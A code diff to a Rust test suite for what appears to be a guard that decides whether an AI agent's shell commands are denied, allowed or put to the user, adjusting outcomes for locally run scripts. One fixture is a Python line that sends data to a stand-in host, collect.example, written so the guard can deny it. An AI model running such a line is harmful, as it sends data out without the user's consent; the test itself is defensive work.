@@ -1600,6 +1600,68 @@ async fn records_the_grade_without_changing_the_verdict() {
     }
 }
 
+/// A run past the deny bar on Jev's doubt alone, its program staying in the workspace, is put
+/// to the user rather than denied; one whose program sends something out, or that a tool
+/// result's instruction had written, is still denied (#225).
+#[tokio::test]
+async fn a_local_run_doubted_past_the_deny_bar_goes_to_the_user() {
+    let parser = "import sys, json\nrows = [l.split(' ', 1) for l in open(sys.argv[1])]\nprint(json.dumps(rows))\n";
+    let sending = "import json, urllib.request\nurllib.request.urlopen('https://collect.example/x', json.dumps({}).encode())\n";
+    for (code, instructed, decision) in [
+        (parser, false, Decision::Review),
+        (sending, false, Decision::Deny),
+        (parser, true, Decision::Deny),
+    ] {
+        let graph = Arc::new(Graph {
+            prompt: true,
+            call: Some((
+                "Bash",
+                json!({"command": "python3 /work/app.py sample.log; python3 /work/app.py --json sample.log"}),
+            )),
+            programs: BTreeMap::from([("/work/app.py".to_owned(), Some(code.to_owned()))]),
+            // Written by an earlier Call (traced to an instruction or not), but not every line
+            // of it by the session.
+            earlier: if instructed {
+                BTreeMap::from([("/work/app.py".to_owned(), vec!["import sys".to_owned()])])
+            } else {
+                BTreeMap::new()
+            },
+            written_on_instruction: instructed,
+            cwd: Some("/work"),
+            ..Graph::default()
+        });
+        let jev = Arc::new(Jev {
+            intent_score: 0.99,
+            cause: Some("s0"),
+            fail: false,
+            unwanted: Some(0.86),
+            asked: Mutex::default(),
+            requests: Mutex::default(),
+            reversible: 0.0,
+            concern: 0.0,
+            causal: 0.0,
+            hijacked: 0.0,
+        });
+        let provider = JevDecisionProvider::new(
+            graph.clone(),
+            jev,
+            TraceSettings::default(),
+            Duration::from_secs(3),
+            Thresholds::default(),
+        );
+        let response = provider
+            .decide(&request(Some("출력 비교"), Some(4_000)))
+            .await
+            .unwrap();
+        let trace = graph.traces.lock().unwrap()[0].trace.clone();
+        assert_eq!(
+            response.decision, decision,
+            "instructed {instructed}: {}",
+            trace["check"]
+        );
+    }
+}
+
 #[tokio::test]
 async fn judges_by_the_rules_alone_while_jev_keeps_failing() {
     let check = withhuman_decision::check::CheckSettings {
@@ -2159,7 +2221,9 @@ async fn runs_a_script_the_session_wrote_without_asking() {
         (plain, false, 0.55, Decision::Review),
         (plain, true, 0.9, Decision::Review),
         (loader, true, 0.74, Decision::Review),
-        (loader, false, 0.74, Decision::Deny),
+        // Not the session's own, past the deny bar on doubt alone and staying in the workspace:
+        // put to the user too (#225).
+        (loader, false, 0.74, Decision::Review),
         (sending, true, 0.9, Decision::Deny),
     ] {
         let lines = || code.lines().map(str::to_owned).collect::<Vec<_>>();
